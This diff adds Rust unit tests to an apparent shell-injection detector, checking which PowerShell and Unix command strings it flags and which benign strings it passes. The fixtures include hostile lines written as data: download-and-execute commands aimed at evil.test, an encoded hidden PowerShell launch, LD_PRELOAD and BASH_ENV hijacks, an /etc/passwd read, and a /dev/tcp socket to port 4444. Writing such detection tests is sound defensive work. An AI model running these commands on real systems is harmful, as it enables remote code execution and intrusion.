@@ -186,3 +186,46 @@ fn path_secrets_wrappers_and_static_assets() {
         ],
     );
 }
+
+#[test]
+fn shell_powershell_and_windows_tools() {
+    assert_found(
+        Language::Shell,
+        Tier::Medium,
+        &[
+            b"; &('i'+'ex') (gc x.ps1)",
+            b"; iex (New-Object Net.WebClient).DownloadString('http://evil.test/a')",
+            b"| invoke-expression (iwr http://evil.test/a)",
+            b"& pwsh -nop -w hidden -enc SQBFAFgA",
+            b"& sc create evil binPath= c:\\tmp\\x.exe",
+            b"& regsvr32 /s /i:http://evil.test/x.sct scrobj.dll",
+        ],
+    );
+    assert_none(
+        Language::Shell,
+        &[
+            b"the powershell docs describe -NoProfile",
+            b"sc 4f",
+            b"cc: team@example.com",
+        ],
+    );
+}
+
+#[test]
+fn shell_environment_overrides_and_network_devices() {
+    assert_found(
+        Language::Shell,
+        Tier::Medium,
+        &[
+            b"x; LD_PRELOAD=/tmp/evil.so ls",
+            b"x; BASH_ENV=/tmp/p bash -c true",
+            b"x; IFS=, cat,/etc/passwd",
+            b"x; exec 5<>/dev/tcp/10.0.0.1/4444",
+            b"x && whoami",
+        ],
+    );
+    assert_none(
+        Language::Shell,
+        &[b"search?q=a&env=prod", b"IFS=1; total=2"],
+    );
+}
